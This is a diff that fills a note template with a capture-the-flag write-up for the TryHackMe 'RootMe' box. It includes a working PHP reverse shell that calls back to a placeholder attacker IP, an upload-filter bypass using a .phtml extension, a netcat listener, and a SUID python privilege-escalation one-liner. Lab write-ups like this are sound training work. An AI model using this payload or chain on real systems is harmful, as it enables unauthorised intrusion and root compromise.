@@ -1,46 +1,75 @@
-# <Machine Name>
+# RootMe
 
-| Field | Value |
-| --- | --- |
-| Platform | TryHackMe |
-| Difficulty | Easy |
-| Link | <room url> |
-| Plan phase | 1.2 Easy CTFs I |
-| Date | YYYY-MM-DD |
-| Time spent | ~ h |
+- **Platform:** TryHackMe
+- **Difficulty:** Easy
+- **Link:** https://tryhackme.com/room/rrootme
+- **Plan phase:** 1.2 Easy CTFs I
+- **Date:** 2026-12-09
+- **Time spent:** ~45min
 
-## Summary
-2-3 lines: what the box looks like and the full attack chain.
+## SUMMARY
+Linux web box. Directory brute forcing reveals an upload panel. The upload filter blocks `.php`, bypassed by uploading the reverse shell as `.phtml`, which Apache still runs as PHP. This gives a www-data shell. A SUID bit on python2.7 allows spawning a root shell via GTFOBins.
 
-## Recon
+## RECON
+
 ```bash
-nmap -sC -sV -oN nmap/initial <IP>
-nmap -p- --min-rate 5000 -oN nmap/allports <IP>
+nmap -sC -sV <IP>
 ```
+
 **Open ports & services:**
 
 | Port | Service | Version | Notes |
 | --- | --- | --- | --- |
-| | | | |
+| 22 | SSH | OpenSSH 8.2p1 | |
+| 80 | HTTP | Apache 2.4.41 | HackIT web app |
 
-## Enumeration
-What you checked and what you found (directories, users, vulnerable versions).
+## ENUMERATION
+```bash
+gobuster dir -u http://<IP> -w /usr/share/wordlists/dirb/common.txt
+```
+- `/panel` → file upload form
+- `/uploads` → where uploaded files land (and get executed)
 
-## Initial Access (Foothold)
-The vulnerability exploited, how you spotted it, and the steps to get a shell.
+## INITIAL ACCESS (FOOTHOLD)
+The upload blocks `.php`. Bypassed by using the `.phtml` extension, still executed as PHP by Apache.
 
-## Privilege Escalation
-How you went from low-priv user to root / SYSTEM.
+Reverse shell `shell.phtml`:
+```php
+<?php
+set_time_limit(0);
+$ip = '<ATTACKER_IP>';
+$port = 4444;
+$sock = fsockopen($ip, $port);
+$proc = proc_open('/bin/bash -i', array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);
+?>
+```
+Steps:
+```bash
+nc -lvnp 4444                              # listener
+# upload shell.phtml via /panel
+# visit http://<IP>/uploads/shell.phtml    # triggers the shell
+```
+Shell obtained as **www-data**. User flag found with `find / -name "user.txt" 2>/dev/null`.
 
-## Flags
-Don't paste flags in cleartext — just note where you found them.
-- [ ] user
-- [ ] root
+## PRIVILEGE ESCALATION
+```bash
+find / -perm -4000 2>/dev/null
+# /usr/bin/python2.7  <-- SUID set (anomaly)
+/usr/bin/python2.7 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+whoami   # root
+cat /root/root.txt
+```
 
-## Lessons Learned
-- New technique or tool:
-- Mistake to avoid next time:
-- Add to Obsidian notes:
+## FLAGS
+- [x] user → found via web shell (/var/www or home)
+- [x] root → /root/root.txt
 
-## References
--
+## LESSONS LEARNED
+- New technique or tool: file upload filter bypass (.phtml); SUID privesc via GTFOBins (python).
+- Mistake to avoid next time: kept dropping the `$` when hand-typing the PHP shell — use nano and double-check with `cat`.
+- Add to Obsidian notes: `find / -perm -4000 2>/dev/null` to list SUID binaries; then check the odd one on GTFOBins.
+
+## REFERENCES
+- https://tryhackme.com/room/rrootme
+- https://gtfobins.github.io/gtfobins/python/
+- https://book.hacktricks.xyz/ (file upload bypass)
